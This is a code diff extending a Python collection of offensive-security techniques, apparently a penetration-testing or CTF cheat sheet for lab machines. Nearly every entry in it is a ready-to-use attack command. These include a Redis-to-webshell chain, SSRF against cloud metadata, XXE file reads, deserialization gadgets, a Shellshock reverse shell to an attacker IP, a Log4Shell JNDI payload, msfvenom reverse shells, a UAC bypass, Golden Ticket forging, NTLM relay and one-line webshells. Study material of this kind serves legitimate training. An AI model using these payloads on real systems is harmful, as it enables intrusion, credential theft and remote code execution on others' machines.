@@ -756,3 +756,338 @@ TECHNIQUES += [
       "A GUI session is sometimes the only way to reach a local-only app or finish a privesc that needs a desktop. The mounted drive is the fastest way to move tools in and loot out.")
 ]
 
+# ===========================================================================
+# EXTENSION PACK
+# ===========================================================================
+
+# --- more Enumeration -------------------------------------------------------
+TECHNIQUES += [
+    t("Enumeration", "SMTP username enumeration", ["smtp", "smtp-user-enum", "email", "users", "enumeration", "port-25"],
+      "smtp-user-enum -M VRFY -U users.txt -t $IP\n"
+      "smtp-user-enum -M RCPT -U users.txt -t $IP",
+      [("-M VRFY", "ask the mail server to verify a mailbox exists"),
+       ("-M RCPT", "fallback method when VRFY is disabled"),
+       ("-U / -t", "username list / target")],
+      "Port 25 will often confirm which usernames are real before you spray them anywhere else. Valid names feed AS-REP roasting and SSH/SMB spraying."),
+
+    t("Enumeration", "Kerberos user enumeration (kerbrute)", ["kerbrute", "kerberos", "active-directory", "users", "enumeration", "stealth"],
+      "kerbrute userenum -d box.htb --dc $IP users.txt",
+      [("userenum", "validate usernames via Kerberos pre-auth responses"),
+       ("-d / --dc", "domain / domain controller"),
+       ("(stealth)", "a bad username and a bad password look different to the KDC")],
+      "The quiet way to find valid AD accounts: pure username enumeration doesn't log a failed logon and doesn't touch lockout counters. Confirmed users then go to AS-REP roasting or a careful spray.",
+      "userenum is safe for lockout; 'kerbrute passwordspray' is NOT - that one tries a password and counts against lockout."),
+
+    t("Enumeration", "Unauthenticated Redis", ["redis", "redis-cli", "nosql", "rce", "enumeration", "port-6379"],
+      "redis-cli -h $IP\n"
+      "$IP:6379> info\n"
+      "$IP:6379> config set dir /var/www/html\n"
+      "$IP:6379> config set dbfilename shell.php\n"
+      "$IP:6379> set x '<?php system($_GET[\"c\"]); ?>'\n"
+      "$IP:6379> save",
+      [("info", "version + whether it's a replica/master (and if auth is off)"),
+       ("config set dir / dbfilename", "point Redis' save path at a web root"),
+       ("save", "writes the key contents to that file - now a webshell")],
+      "Redis on 6379 with no password lets you write arbitrary files: a webshell into a web root, or an SSH key into ~/.ssh/authorized_keys. One of the cleanest unauth-to-RCE chains."),
+
+    t("Enumeration", "rsync module enumeration", ["rsync", "file-transfer", "enumeration", "port-873", "anonymous"],
+      "rsync -av --list-only rsync://$IP/\n"
+      "rsync -av rsync://$IP/share/ ./loot/",
+      [("--list-only", "list the exposed modules without downloading"),
+       ("rsync://$IP/share/", "pull (or push) a module's contents"),
+       ("port 873", "rsync daemon - frequently anonymous")],
+      "Exposed rsync modules leak files and sometimes allow writing - drop a cron or an authorized_keys where it syncs. Always list first, then pull anything readable for offline grep."),
+
+    t("Enumeration", "DNS subdomain brute-force", ["dns", "gobuster", "subdomain", "enumeration", "bruteforce"],
+      "gobuster dns -d box.htb -r $IP -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt",
+      [("dns", "brute-force real DNS records, not vhosts"),
+       ("-d", "the parent domain"),
+       ("-r $IP", "use the box's DNS server as the resolver")],
+      "When a zone transfer is refused, brute the names instead. Different from vhost fuzzing: this resolves actual DNS records (and can reveal internal hosts the DNS server knows about).")
+]
+
+# --- Web Exploitation class -------------------------------------------------
+TECHNIQUES += [
+    t("Web Exploitation", "Server-Side Request Forgery (SSRF)", ["ssrf", "web", "cloud", "metadata", "internal", "gopher"],
+      "http://$IP/fetch?url=http://127.0.0.1:8080/admin\n"
+      "http://$IP/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      [("url=http://127.0.0.1:...", "make the server hit its own internal-only services"),
+       ("169.254.169.254", "the cloud metadata endpoint - leaks IAM creds on AWS"),
+       ("gopher://", "smuggle raw bytes to talk to Redis/MySQL/SMTP internally")],
+      "Turn the server into your proxy to reach things you can't: internal admin panels, cloud metadata, and port scans of the internal network.",
+      "Filter blocking 'localhost'/'127.0.0.1'? Try 127.1, 0177.0.0.1, 2130706433 (decimal), or [::1]."),
+
+    t("Web Exploitation", "XML External Entity (XXE)", ["xxe", "web", "xml", "file-read", "ssrf", "svg"],
+      '<?xml version="1.0"?>\n'
+      '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>\n'
+      "<root><name>&xxe;</name></root>\n"
+      "# source read:  php://filter/convert.base64-encode/resource=index.php",
+      [("<!ENTITY xxe SYSTEM \"file://...\">", "define an entity that points at a local file"),
+       ("&xxe;", "reference it so the parser inlines the file into the response"),
+       ("php://filter", "base64-wrap source so XML-breaking chars survive")],
+      "Any XML sink - SOAP APIs, file uploads that parse .docx/.svg/.xml - can be coerced into reading local files or making SSRF requests. Confirm with /etc/passwd."),
+
+    t("Web Exploitation", "Insecure deserialization", ["deserialization", "web", "ysoserial", "java", "php", "rce"],
+      "java -jar ysoserial.jar CommonsCollections5 'bash -c {echo,BASE64}|{base64,-d}|bash' | base64 -w0\n"
+      "# PHP: craft an O:<len>:\"Class\":... gadget hitting __wakeup/__destruct",
+      [("ysoserial <gadget>", "build a serialized object that runs code when deserialized"),
+       ("CommonsCollections5", "a common Java gadget chain - try several"),
+       ("base64 blob", "paste into the cookie/param/ViewState that the app deserializes")],
+      "Apps that unserialize user data (Java ViewState/JSF, PHP objects, .NET) run your gadget on load.",
+      "Tell-tale signs: a Java serialized blob base64-decodes to bytes starting 'rO0AB'; .NET ViewState starts with a long base64 beginning with '/w' or 'AAEA'."),
+
+    t("Web Exploitation", "IDOR / broken access control", ["idor", "access-control", "web", "authorization", "privilege-escalation"],
+      "GET /api/user/1   ->   GET /api/user/2\n"
+      "POST /update {\"role\":\"user\"}   ->   {\"role\":\"admin\"}\n"
+      "forced browse:  /admin  /api/admin  /user/2/invoice",
+      [("swap the id", "access another object you shouldn't (horizontal)"),
+       ("change the role/flag", "grant yourself more rights (vertical)"),
+       ("forced browsing", "hit privileged endpoints directly - no link needed")],
+      "No server-side ownership check means the ID in the request is the only thing guarding the data. Increment it, tamper roles, and brute hidden endpoints."),
+
+    t("Web Exploitation", "Tomcat manager WAR deploy", ["tomcat", "war", "jsp", "web", "rce", "default-creds"],
+      "msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f war -o s.war\n"
+      'curl --upload-file s.war "http://tomcat:s3cret@$IP:8080/manager/text/deploy?path=/s"\n'
+      "curl http://$IP:8080/s/   # triggers the shell",
+      [("/manager/text/deploy", "the authenticated deploy endpoint"),
+       ("-f war", "package the JSP shell as a deployable web app"),
+       ("tomcat:s3cret", "try default creds: tomcat/tomcat, admin/admin, tomcat/s3cret")],
+      "Authenticated Tomcat manager = RCE: deploy a JSP webshell as a WAR, then browse to it. Brute /manager/html with the default credential list first."),
+
+    t("Web Exploitation", "Jenkins Groovy script console", ["jenkins", "groovy", "web", "rce", "ci"],
+      "// at /script :\n"
+      'String host="10.10.14.x";int port=443;String cmd="/bin/bash";'
+      "Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();"
+      "Socket s=new Socket(host,port); /* wire streams */",
+      [("/script", "Jenkins' Groovy console - runs code as the Jenkins user"),
+       ("ProcessBuilder", "spawn a process = OS command execution"),
+       ("(auth)", "often weak/default creds, sometimes anonymous")],
+      "Reaching /script is instant RCE. Even without it, the build-step configuration lets you run shell commands. Jenkins usually runs as a privileged service account."),
+
+    t("Web Exploitation", "Werkzeug / Flask debug console", ["werkzeug", "flask", "python", "web", "rce", "debug"],
+      "http://$IP/console   (if debug=True)\n"
+      "# or trigger an error to get the interactive traceback + PIN prompt",
+      [("/console", "Werkzeug's interactive Python shell when debug mode is on"),
+       ("PIN", "derivable from machine details leaked in tracebacks"),
+       ("debug=True", "the misconfiguration - never meant for production")],
+      "A Flask app left in debug mode exposes a Python console = RCE. If it's PIN-locked, the PIN is computable from information the traceback itself leaks (username, machine-id, module path)."),
+
+    t("Web Exploitation", "Exposed .git directory dump", ["git", "git-dumper", "web", "source-disclosure", "secrets"],
+      "git-dumper http://$IP/.git/ ./loot\n"
+      "cd loot && git log -p | grep -iE 'pass|secret|key|token'",
+      [("git-dumper", "reconstruct the repo from an exposed .git/ folder"),
+       ("git log -p", "read the full history - deleted secrets still live in old commits"),
+       ("grep", "sweep for credentials and keys")],
+      "Developers deploy the .git folder by accident constantly. Dumping it gives you the full source (find the logic/vulns) and often credentials buried in the commit history.")
+]
+
+# --- named CVE chains -------------------------------------------------------
+TECHNIQUES += [
+    t("Access & Shells", "EternalBlue (MS17-010)", ["eternalblue", "ms17-010", "smb", "windows", "rce", "cve"],
+      "nmap -p445 --script smb-vuln-ms17-010 $IP\n"
+      "# manual (no Metasploit): AutoBlue-MS17-010\n"
+      "python3 eternalblue_exploit7.py $IP shellcode/sc_x64.bin",
+      [("smb-vuln-ms17-010", "the NSE check that confirms the box is vulnerable"),
+       ("AutoBlue", "a scripted manual exploit - keeps your Metasploit allowance free"),
+       ("shellcode", "generate it with the repo's shell_prep.sh to call back to you")],
+      "SMBv1 RCE to SYSTEM on Win7/2008-era hosts. Confirm with the NSE script first; use the Python exploit so you don't spend your one-and-only Metasploit box on it.",
+      "The MSF module is more reliable but costs your single Metasploit use - weigh it against saving MSF for a harder target."),
+
+    t("Web Exploitation", "Shellshock (CVE-2014-6271)", ["shellshock", "cgi", "bash", "web", "rce", "cve"],
+      'curl -H "User-Agent: () { :;}; echo; /bin/bash -i >& /dev/tcp/10.10.14.x/443 0>&1" http://$IP/cgi-bin/status',
+      [("() { :;};", "a bash function definition - the trigger"),
+       ("; <command>", "bash runs whatever trails the definition"),
+       ("/cgi-bin/", "look here: CGI scripts pass headers into bash's environment")],
+      "Any CGI that shells out runs your payload because vulnerable bash executes code trailing a function definition in an environment variable. Smuggle it in User-Agent, Cookie or Referer."),
+
+    t("Web Exploitation", "Log4Shell (CVE-2021-44228)", ["log4shell", "log4j", "jndi", "java", "web", "rce", "cve"],
+      "# inject into any logged field (header, username, search):\n"
+      "${jndi:ldap://10.10.14.x:1389/a}\n"
+      "# serve the payload: JNDIExploit / rogue-jndi on :1389",
+      [("${jndi:ldap://...}", "makes vulnerable Log4j do a JNDI lookup"),
+       ("JNDI server", "responds with a reference to a remote Java class"),
+       ("(result)", "the app downloads and executes that class = RCE")],
+      "If a Java app logs attacker-controlled input, this string turns a log line into code execution. Try it in User-Agent, X-Forwarded-For and any form field; watch your JNDI server for the hit.")
+]
+# --- more Linux Privesc -----------------------------------------------------
+TECHNIQUES += [
+    t("Linux Privesc", "Wildcard injection (tar / chown in cron)", ["wildcard", "tar", "cron", "privesc", "linux", "argument-injection"],
+      "# a root cron runs:  tar czf /backup/b.tgz *   in a dir you can write to\n"
+      "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' > x.sh\n"
+      "echo '' > '--checkpoint=1'\n"
+      "echo '' > '--checkpoint-action=exec=sh x.sh'",
+      [("*", "the shell expands it to every filename, including ones that look like flags"),
+       ("--checkpoint-action=exec=", "a real tar option - run a command mid-archive"),
+       ("files named like options", "tar reads them as arguments, not data")],
+      "When a root job runs tar/chown/rsync with a wildcard in a directory you control, plant files whose names are command-line options. The tool executes your script as root.",
+      "Same trick works with rsync (-e), chown (--reference) and other tools that take option-style arguments."),
+
+    t("Linux Privesc", "LD_PRELOAD / LD_LIBRARY_PATH via sudo", ["ld-preload", "sudo", "privesc", "linux", "shared-library", "env-keep"],
+      "# sudo -l shows:  env_keep+=LD_PRELOAD\n"
+      "gcc -fPIC -shared -o /tmp/x.so x.c -nostartfiles   # x.c defines _init() -> setuid(0);system(\"/bin/bash\")\n"
+      "sudo LD_PRELOAD=/tmp/x.so <any-allowed-command>",
+      [("env_keep+=LD_PRELOAD", "sudo preserves your LD_PRELOAD into the root process"),
+       ("_init()", "runs as the library loads, before the real program - as root"),
+       ("LD_PRELOAD=/tmp/x.so", "force your library into the sudo'd binary")],
+      "If a sudo rule keeps LD_PRELOAD (or LD_LIBRARY_PATH), your shared object loads into the root process and its constructor gives you a root shell - no matter which command is allowed."),
+
+    t("Linux Privesc", "Writable systemd service / timer", ["systemd", "service", "timer", "privesc", "linux", "writable"],
+      "find /etc/systemd/system -writable 2>/dev/null\n"
+      "# edit ExecStart= to your payload, then:\n"
+      "systemctl daemon-reload && sudo systemctl restart vuln.service",
+      [("/etc/systemd/system", "unit files - services run as root unless told otherwise"),
+       ("ExecStart=", "the binary/script a unit runs; writable = root"),
+       ("daemon-reload", "make systemd pick up your edit")],
+      "The modern cron. A writable unit file - or a writable binary that a root unit calls - is root. Check both the .service files and the paths inside their ExecStart."),
+
+    t("Linux Privesc", "screen / tmux session hijack", ["screen", "tmux", "privesc", "linux", "session-hijack"],
+      "screen -ls                # look for a root-owned session\n"
+      "screen -x root/<id>        # attach to it\n"
+      "ls -la /tmp /var/tmp | grep -i tmux ; tmux -S <socket> attach",
+      [("screen -x", "attach to a shared session you don't own"),
+       ("-S <socket>", "tmux: point at another user's socket file"),
+       ("world-accessible socket", "the misconfig - a root session left attachable")],
+      "Admins leave detached root screen/tmux sessions with loose socket permissions. Attach and you're in a live root shell - no exploit, no password."),
+
+    t("Linux Privesc", "Python library / module hijack", ["python", "library-hijack", "privesc", "linux", "pythonpath", "sudo"],
+      "# a root script does:  import config   (and runs from a dir you can write)\n"
+      "echo 'import os; os.setuid(0); os.system(\"/bin/bash\")' > config.py",
+      [("import <module>", "Python searches the script's own directory first"),
+       ("writable dir / PYTHONPATH", "drop your module earlier in the search path"),
+       ("os.setuid(0)", "your code runs as root when the script imports it")],
+      "If root runs a Python script that imports a module from a path you can write to (its own folder, or a PYTHONPATH sudo keeps), your look-alike module executes as root. Pairs with a sudo-runnable script."),
+]
+
+# --- more Windows Privesc ---------------------------------------------------
+TECHNIQUES += [
+    t("Windows Privesc", "AlwaysInstallElevated", ["alwaysinstallelevated", "msi", "privesc", "windows", "registry"],
+      'reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\n'
+      'reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\n'
+      "msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f msi -o x.msi\n"
+      "msiexec /quiet /qn /i x.msi",
+      [("both keys = 0x1", "any .msi installs with SYSTEM privileges"),
+       ("-f msi", "build the payload as an installer package"),
+       ("msiexec /quiet /i", "install it silently -> SYSTEM")],
+      "When both the HKLM and HKCU keys are set to 1, any user can install an MSI as SYSTEM. winPEAS flags it; it's one of the fastest Windows wins."),
+
+    t("Windows Privesc", "UAC bypass (fodhelper)", ["uac", "fodhelper", "bypass", "windows", "privesc", "registry"],
+      'reg add "HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command" /d "cmd /c start C:\\Temp\\s.exe" /f\n'
+      'reg add "HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command" /v DelegateExecute /f\n'
+      "start fodhelper.exe",
+      [("ms-settings\\Shell\\Open\\command", "fodhelper reads this key when it auto-elevates"),
+       ("DelegateExecute (empty)", "forces it to use your command value"),
+       ("fodhelper.exe", "an auto-elevating trusted binary - runs your cmd high-integrity")],
+      "You're in the admin group but stuck at medium integrity (a UAC-limited shell). fodhelper auto-elevates and executes your registry command, handing you a high-integrity shell."),
+
+    t("Windows Privesc", "DLL hijacking", ["dll-hijacking", "windows", "privesc", "procmon", "search-order"],
+      "# find a privileged process loading a missing DLL from a writable path (ProcMon: 'NAME NOT FOUND')\n"
+      "msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f dll -o hijack.dll\n"
+      "copy hijack.dll C:\\writable\\path\\missing.dll",
+      [("NAME NOT FOUND", "ProcMon shows the process looking for a DLL that isn't there"),
+       ("writable path in search order", "drop your DLL where it looks first"),
+       ("-f dll", "your payload as a DLL the process will load")],
+      "Windows checks the application directory before system paths. A SYSTEM process that can't find a DLL, plus a writable directory in its search order, equals code execution as SYSTEM."),
+
+    t("Windows Privesc", "Scheduled task abuse", ["scheduled-task", "schtasks", "windows", "privesc", "writable"],
+      "schtasks /query /fo LIST /v | findstr /i \"TaskName Run As User Task To Run\"\n"
+      "icacls C:\\path\\to\\task.bat    # is it writable?",
+      [("schtasks /query /v", "list tasks, who they run as, and what they run"),
+       ("Task To Run", "the binary/script - check its permissions with icacls"),
+       ("writable + runs as SYSTEM", "overwrite it and wait for the trigger")],
+      "A scheduled task that runs as SYSTEM but calls a script or binary you can modify is a reliable, patient root. Overwrite the target and let the schedule fire."),
+
+    t("Windows Privesc", "runas with saved credentials", ["runas", "cmdkey", "windows", "privesc", "stored-creds"],
+      "cmdkey /list\n"
+      'runas /savecred /user:BOX\\Administrator "cmd /c C:\\Temp\\s.exe"',
+      [("cmdkey /list", "shows stored credentials you can reuse"),
+       ("/savecred", "use the saved password without knowing it"),
+       ("/user:...", "run as that account")],
+      "When cmdkey lists saved admin/domain credentials, runas /savecred executes commands as that user - you never need to see the password. Common right after credential hunting.")
+]
+
+# --- more Active Directory --------------------------------------------------
+TECHNIQUES += [
+    t("Active Directory", "ADCS ESC1 (certipy)", ["adcs", "certipy", "esc1", "active-directory", "certificate", "privesc"],
+      "certipy find -u user@box.htb -p pass -dc-ip $IP -vulnerable -stdout\n"
+      "certipy req -u user@box.htb -p pass -ca 'BOX-CA' -template VulnTemplate -upn administrator@box.htb\n"
+      "certipy auth -pfx administrator.pfx -dc-ip $IP",
+      [("find -vulnerable", "scan cert templates for misconfigurations (ESC1-8)"),
+       ("req -template -upn administrator", "request a cert AS the admin (template allows SAN)"),
+       ("auth -pfx", "PKINIT with the cert -> get the admin's TGT and NT hash")],
+      "A cert template that lets a low-priv user specify the subject (ESC1) means you request a certificate as Domain Admin and authenticate with it. certipy hands you the admin hash at the end."),
+
+    t("Active Directory", "Pass-the-Ticket", ["pass-the-ticket", "kerberos", "ccache", "active-directory", "lateral-movement"],
+      "export KRB5CCNAME=/tmp/admin.ccache\n"
+      "psexec.py -k -no-pass box.htb/administrator@dc.box.htb\n"
+      "# Windows: mimikatz  kerberos::ptt ticket.kirbi",
+      [("KRB5CCNAME", "point impacket at a stolen/forged Kerberos ticket"),
+       ("-k -no-pass", "authenticate with Kerberos only, no password/hash"),
+       ("ptt", "mimikatz injects a .kirbi ticket into your session")],
+      "Kerberos tickets are credentials. Harvest a .ccache (often world-readable in /tmp on Linux-joined hosts) or a .kirbi, then reuse it to move laterally without ever cracking a password."),
+
+    t("Active Directory", "Golden Ticket", ["golden-ticket", "krbtgt", "ticketer", "active-directory", "persistence"],
+      "ticketer.py -nthash <krbtgt_hash> -domain-sid S-1-5-21-... -domain box.htb administrator\n"
+      "export KRB5CCNAME=administrator.ccache ; psexec.py -k -no-pass box.htb/administrator@dc.box.htb",
+      [("-nthash <krbtgt>", "the krbtgt hash signs all TGTs - get it from DCSync"),
+       ("-domain-sid", "the domain SID (from 'lookupsid.py' or whoami /user)"),
+       ("administrator", "forge a TGT for any user, even nonexistent ones")],
+      "With the krbtgt hash you forge your own TGTs for anyone - the domain's master key. Endgame persistence: survives password resets of every account except krbtgt itself."),
+
+    t("Active Directory", "NTLM relay (ntlmrelayx)", ["ntlmrelay", "ntlmrelayx", "responder", "active-directory", "smb-signing", "mitm"],
+      "# Responder.conf: SMB=Off, HTTP=Off  (so you capture, don't answer)\n"
+      "ntlmrelayx.py -tf targets.txt -smb2support\n"
+      "ntlmrelayx.py -t smb://$IP -smb2support -c 'powershell -enc ...'",
+      [("-tf / -t", "hosts to relay the captured auth TO"),
+       ("relay (not crack)", "forward the NTLM auth to another host as the victim"),
+       ("needs SMB signing OFF", "on the target, or the relay is rejected")],
+      "Instead of cracking a captured NetNTLM hash, replay it live against a host where SMB signing is disabled - dumping its SAM or running a command as the relayed user. Pair with Responder or a coercion like PetitPotam."),
+
+    t("Active Directory", "BloodHound - the queries that matter", ["bloodhound", "cypher", "active-directory", "attack-path", "enumeration"],
+      "# in the GUI, after marking your foothold as Owned:\n"
+      "Shortest Paths to Domain Admins\n"
+      "Find Principals with DCSync Rights\n"
+      "List all Kerberoastable Accounts / Find AS-REP Roastable Users",
+      [("Mark as Owned", "seeds the graph with what you already control"),
+       ("Shortest Paths to DA", "the headline query - your route to the top"),
+       ("DCSync / Kerberoastable", "pre-built queries that name the next target")],
+      "BloodHound's value is the pre-canned analytics: they convert thousands of ACLs into 'compromise this account next'. Always mark owned nodes so the paths start from reality.")
+]
+
+# --- more Pivoting ----------------------------------------------------------
+TECHNIQUES += [
+    t("Pivoting & Tunneling", "sshuttle (transparent subnet VPN)", ["sshuttle", "pivoting", "ssh", "tunnel", "subnet"],
+      "sshuttle -r user@$IP 172.16.0.0/24\n"
+      "sshuttle -r user@$IP 172.16.0.0/24 --dns",
+      [("-r user@$IP", "the SSH pivot you have creds on"),
+       ("172.16.0.0/24", "the internal subnet to route through it"),
+       ("--dns", "also tunnel DNS lookups")],
+      "The least fiddly pivot when you have SSH on the foothold: it transparently routes a whole subnet over SSH, so every local tool reaches the inner network natively - no proxychains, no SOCKS caveats."),
+
+    t("Pivoting & Tunneling", "plink reverse forward (Windows)", ["plink", "putty", "windows", "pivoting", "port-forward"],
+      "plink.exe -ssh -R 3389:127.0.0.1:3389 user@10.10.14.x -pw pass",
+      [("plink.exe", "PuTTY's command-line SSH client - drop it on the Windows pivot"),
+       ("-R 3389:127.0.0.1:3389", "expose the pivot's RDP back to your Kali"),
+       ("-pw", "password inline (it's a throwaway box)")],
+      "A pre-chisel way to pivot from a Windows host that has no OpenSSH: plink dials back to an SSH server on your Kali and reverse-forwards an internal port to you."),
+
+    t("Pivoting & Tunneling", "socat single-port relay", ["socat", "pivoting", "port-forward", "relay"],
+      "# on the compromised pivot:\n"
+      "socat TCP-LISTEN:8080,fork,reuseaddr TCP:172.16.0.5:80",
+      [("TCP-LISTEN:8080", "open a port on the pivot"),
+       ("fork", "handle more than one connection"),
+       ("TCP:172.16.0.5:80", "forward everything to the internal host:port")],
+      "When you only need to reach one internal service and don't want a full tunnel, socat relays a single port through the pivot. Minimal, no config, works anywhere socat runs.")
+]
+
+# --- webshells --------------------------------------------------------------
+TECHNIQUES += [
+    t("Access & Shells", "One-line webshells", ["webshell", "php", "jsp", "aspx", "rce", "upload"],
+      "php:  <?php system($_GET['c']); ?>\n"
+      "jsp:  <% Runtime.getRuntime().exec(request.getParameter(\"c\")); %>\n"
+      "aspx: <% Response.Write(new ActiveXObject(\"WScript.Shell\").Exec(Request[\"c\"]).StdOut.ReadAll()); %>",
+      [("system/exec", "run the command passed in the 'c' parameter"),
+       ("match the stack", "php for LAMP, jsp for Tomcat/Java, aspx for IIS"),
+       ("browse ?c=id", "trigger it once it's in a web-served directory")],
+      "When an upload or a file-write primitive (LFI, Redis, rsync, SMB share mapped to a web root) lets you drop a file, a one-liner in the right language is your foothold. Then upgrade to a reverse shell.")
+]
+
